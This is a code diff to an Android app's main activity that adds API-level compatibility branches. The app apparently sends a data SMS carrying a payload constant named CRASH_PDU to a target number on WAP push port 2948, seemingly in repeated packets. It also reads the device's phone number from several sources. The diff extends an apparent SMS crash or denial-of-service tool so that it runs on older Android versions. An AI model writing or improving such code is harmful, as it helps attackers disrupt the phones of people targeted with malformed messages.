@@ -10,6 +10,7 @@ import android.content.IntentFilter;
 import android.content.pm.PackageManager;
 import android.graphics.Color;
 import android.graphics.Typeface;
+import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
@@ -94,7 +95,12 @@ public class MainActivity extends Activity {
         super.onCreate(savedInstanceState);
         
         getWindow().getDecorView().setBackgroundColor(Color.parseColor("#121212"));
-        registerReceiver(smsStatusReceiver, new IntentFilter(SMS_SENT_ACTION), Context.RECEIVER_EXPORTED);
+        
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
+            registerReceiver(smsStatusReceiver, new IntentFilter(SMS_SENT_ACTION), Context.RECEIVER_EXPORTED);
+        } else {
+            registerReceiver(smsStatusReceiver, new IntentFilter(SMS_SENT_ACTION));
+        }
 
         ScrollView mainScroll = new ScrollView(this);
         mainScroll.setBackgroundColor(Color.parseColor("#121212"));
@@ -333,14 +339,26 @@ public class MainActivity extends Activity {
         if (s == null) return null;
         SubscriptionManager sm = (SubscriptionManager) getSystemService(Context.TELEPHONY_SUBSCRIPTION_SERVICE);
         int subId = s.getSubscriptionId();
-        try {
-            String n = sm.getPhoneNumber(subId);
-            if (n != null && !n.isEmpty()) return n;
-        } catch (Exception ignored) {}
-        try {
-            String n = sm.getPhoneNumber(subId, SubscriptionManager.PHONE_NUMBER_SOURCE_IMS);
-            if (n != null && !n.isEmpty()) return n;
-        } catch (Exception ignored) {}
+        
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
+            try {
+                String n = sm.getPhoneNumber(subId);
+                if (n != null && !n.isEmpty()) return n;
+            } catch (Exception ignored) {}
+            try {
+                String n = sm.getPhoneNumber(subId, SubscriptionManager.PHONE_NUMBER_SOURCE_IMS);
+                if (n != null && !n.isEmpty()) return n;
+            } catch (Exception ignored) {}
+            try {
+                String n = sm.getPhoneNumber(subId, SubscriptionManager.PHONE_NUMBER_SOURCE_CARRIER);
+                if (n != null && !n.isEmpty()) return n;
+            } catch (Exception ignored) {}
+            try {
+                String n = sm.getPhoneNumber(subId, SubscriptionManager.PHONE_NUMBER_SOURCE_UICC);
+                if (n != null && !n.isEmpty()) return n;
+            } catch (Exception ignored) {}
+        }
+        
         String n = s.getNumber();
         if (n != null && !n.isEmpty()) return n;
         return null;
@@ -458,11 +476,22 @@ public class MainActivity extends Activity {
 
     private void sendNextPacket() {
         try {
-            SmsManager mgr = getSystemService(SmsManager.class).createForSubscriptionId(currentSubId);
+            SmsManager mgr;
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
+                mgr = getSystemService(SmsManager.class).createForSubscriptionId(currentSubId);
+            } else {
+                mgr = SmsManager.getDefault();
+            }
             
             Intent sentIntent = new Intent(SMS_SENT_ACTION);
             sentIntent.setPackage(getPackageName());
-            PendingIntent sentPI = PendingIntent.getBroadcast(this, 0, sentIntent, PendingIntent.FLAG_UPDATE_CURRENT | PendingIntent.FLAG_IMMUTABLE);
+            
+            int flags = PendingIntent.FLAG_UPDATE_CURRENT;
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+                flags |= PendingIntent.FLAG_IMMUTABLE;
+            }
+            
+            PendingIntent sentPI = PendingIntent.getBroadcast(this, 0, sentIntent, flags);
             
             mgr.sendDataMessage(currentTarget, null, (short) 2948, CRASH_PDU, sentPI, null);
         } catch (Exception e) {
